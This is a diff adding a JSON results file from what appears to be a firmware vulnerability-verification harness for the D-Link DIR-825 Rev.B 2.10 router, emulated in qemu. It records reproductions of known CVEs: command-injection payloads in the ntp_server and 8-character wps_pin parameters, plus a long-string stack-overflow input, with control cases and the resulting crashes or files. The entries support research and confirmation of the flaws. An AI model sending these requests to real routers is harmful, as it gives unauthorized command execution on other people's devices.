@@ -1,0 +1,64 @@
+{
+  "schema": "dir825-new-keep-live/1",
+  "target": "D-Link DIR-825 Rev.B 2.10",
+  "binary_sha256": "6e6b2590d291be3c0cadea95e2dd82ee0b28c7e0c9802511bda970f5d97c508f",
+  "harness": "qemu-mips; default nvram; 17-byte auth key patched at con_info+0x14 for admin login (test-harness repair, not exploit)",
+  "sub_414134": {
+    "address": "0x414134",
+    "endpoint": "/ntp_sync.cgi",
+    "source_param": "ntp_server",
+    "sink": "system via sprintf(v9,...)",
+    "cve_matches": [
+      "CVE-2019-9122",
+      "CVE-2020-10214"
+    ],
+    "command_injection": {
+      "request": "POST /ntp_sync.cgi ntp_server=;echo PWNED > /tmp/dir825_ntp_pwn;# (admin login after auth-key patch)",
+      "status": "crash",
+      "signal": "SIGSEGV",
+      "elapsed": 0.2,
+      "resp_len": 320,
+      "stderr_excerpt": "ntpclient: option requires an argument -- h ... qemu: uncaught target signal 11 (Segmentation fault) - core dumped",
+      "marker": "/tmp/dir825_ntp_pwn",
+      "marker_content": "PWNED"
+    },
+    "control": {
+      "ntp_server": "127.0.0.1",
+      "status": "no-crash",
+      "elapsed": 0.7,
+      "resp_len": 320,
+      "marker_exists": false
+    },
+    "stack_overflow": {
+      "ntp_server": "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+      "status": "crash",
+      "signal": "SIGSEGV",
+      "elapsed": 0.3,
+      "resp_len": 0
+    }
+  },
+  "sub_413868": {
+    "address": "0x413868",
+    "endpoint": "/apc_client_pin.cgi",
+    "source_param": "wps_pin",
+    "sink": "system via sprintf(v22,...) in fork child",
+    "cve_matches": [
+      "CVE-2024-57595 (known NVD description says DIR-825 Rev.B 2.03; reproduced on 2.10)"
+    ],
+    "constraint": "wps_pin must have strlen == 8 to take the sprintf branch",
+    "command_injection": {
+      "request": "POST /apc_client_pin.cgi wps_pin=';ls>x # (8 chars)",
+      "status": "no-crash",
+      "resp_len": 320,
+      "artifact": "rootfs /x",
+      "artifact_content": "bin\\ndev\\netc\\ninclude\\nlib\\nlinuxrc\\nlost+found\\nproc\\nroot\\nsbin\\nshare\\ntmp\\nusr\\nvar\\nwww\\nx\\n"
+    },
+    "control": {
+      "wps_pin": "12345678",
+      "status": "no-crash",
+      "resp_len": 320,
+      "x_exists": false
+    }
+  },
+  "conclusion": "The two newly promoted full-static keeps are confirmed live. sub_414134 is the ntp_server command injection (CVE-2019-9122) and long-parameter overflow (CVE-2020-10214); sub_413868 is the known apc_client_pin.cgi wps_pin command injection (CVE-2024-57595, described for 2.03). No independent new CVE established."
+}
